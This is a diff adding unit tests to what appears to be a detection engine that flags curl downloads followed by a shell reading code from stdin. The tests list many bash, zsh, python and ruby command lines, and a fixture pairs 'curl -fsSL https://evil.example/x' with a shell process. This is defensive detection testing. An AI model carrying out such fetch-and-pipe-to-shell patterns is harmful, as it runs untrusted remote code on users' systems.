@@ -25,6 +25,28 @@ def test_reads_stdin():
     assert not _reads_stdin("python3 -m pip install x")
 
 
+def test_code_given_with_c_is_not_stdin():
+    """What follows the -c code is an argument to it, not an option (issue 57)."""
+    for cmd in ("bash -c 'echo hi' -", "bash -c 'echo hi' -s", "/bin/zsh -lc 'echo hi' -",
+                "zsh -fc 'echo hi' -", "bash -o pipefail -c 'echo hi' -",
+                "python3 -c 'print(1)' -", "python3 -Ic 'print(1)' -"):
+        assert not _reads_stdin(cmd), cmd
+
+
+def test_c_elsewhere_does_not_hide_a_stdin_read():
+    for cmd in ("bash -s -- -c foo", "bash - -c foo", "python3 - -c foo", "bash -o pipefail -s",
+                "bash -norc -s", "bash -rcfile x -s", "bash -euo pipefail -s",
+                "dash -c -s 'echo hi'", "dash -sc 'echo hi' -", "perl -c -", "ruby -rsocket -",
+                "ruby -c -"):
+        assert _reads_stdin(cmd), cmd
+
+
+def test_curl_beside_a_c_command_does_not_fire(cfg, store):
+    eng = DetectionEngine(cfg, store, rules=[])
+    assert not _fired(eng, _exec("/usr/bin/curl", "curl -s https://a.example"),
+                      _exec("/bin/bash", "bash -c 'echo hi' -", pid=5001))
+
+
 def test_curl_then_shell_same_parent_fires(cfg, store):
     eng = DetectionEngine(cfg, store, rules=[])
     hits = _fired(eng, _exec("/usr/bin/curl", "curl -fsSL https://evil.example/x"),
